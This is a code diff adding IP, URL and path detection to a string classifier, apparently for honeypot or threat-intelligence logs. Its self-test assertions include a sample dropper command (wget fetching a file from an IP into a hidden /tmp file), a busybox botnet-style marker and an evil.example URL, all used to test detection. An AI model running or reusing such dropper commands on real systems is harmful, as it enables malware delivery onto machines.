@@ -53,6 +53,46 @@ def string_kind(value):
     return None
 
 
+# Kinds a string can hold besides its shape: an address or a file path inside a
+# command, payload or sentence. `kind=ip` finds all of them.
+KIND_VERSION = 1  # bump when the rules change; the backfill redoes older docs
+MIN_KIND_LEN = 6  # shorter strings are never classified
+EMBED_IP = re.compile(r"(?<![\d.])(?:\d{1,3}\.){3}\d{1,3}(?![\d.]*\d)(?::\d{1,5})?")
+EMBED_URL = re.compile(r"\b(?:https?|ftp|tftp)://[^\s\"'<>]+", re.I)
+EMBED_PATH = re.compile(
+    r"(?:^|[\s\"'=;|(])(?:/(?:tmp|var|etc|bin|usr|dev|proc|sys|mnt|home|root|sbin|lib|opt)"
+    r"(?:/[\w.@+-]+)+|[A-Za-z]:\\[\w.\\-]+)"
+)
+
+
+def _has_ip(v):
+    for m in EMBED_IP.finditer(v):
+        host = m.group().split(":")[0]
+        if all(int(o) <= 255 for o in host.split(".")) and not NOISE_IP.search(host):
+            return True
+    return False
+
+
+def kinds_of(value):
+    """All kinds of a string, primary (`string_kind`) first. A noise IP or a
+    string under MIN_KIND_LEN has none."""
+    v = " ".join(value.split())
+    if len(v) < MIN_KIND_LEN:
+        return []
+    primary = string_kind(v)
+    if primary == "ip" and not _has_ip(v):
+        primary = None
+    out = [primary] if primary else []
+    for kind, found in (
+        ("ip", _has_ip),
+        ("url", lambda x: bool(EMBED_URL.search(x))),
+        ("path", lambda x: bool(EMBED_PATH.search(x))),
+    ):
+        if kind not in out and found(v):
+            out.append(kind)
+    return out
+
+
 if __name__ == "__main__":
     k = string_kind
     assert (
@@ -76,4 +116,18 @@ if __name__ == "__main__":
     assert k("update.example.ru") == "domain" and k("/var/run/x.pid") == "path"
     assert k("/bin/busybox ECCHI") == "cmd" and k("Mozilla/5.0 (X11)") == "ua"
     assert k("hello world, nothing here") is None and k("libc.so.6") is None
+    ks = kinds_of
+    assert ks("wget http://1.2.3.4/x -O /tmp/.z") == ["dropper", "ip", "url", "path"]
+    assert ks("/bin/busybox ECCHI") == ["cmd", "path"] and ks("185.1.2.3:23") == ["ip"]
+    assert ks("connecting to 1.2.3.4 failed") == ["ip"]
+    assert ks("GET /x http://evil.example/a?b=1") == ["url"]
+    for neg in (
+        "text/html",
+        "application/json",
+        "300.1.1.1",
+        "v1.2.3.4.5",
+        "127.0.0.1",
+    ):
+        assert ks(neg) == [], neg
+    assert ks("x=1.2.3") == [] and ks("1.2.3.4") == ["ip"]
     print("ok")
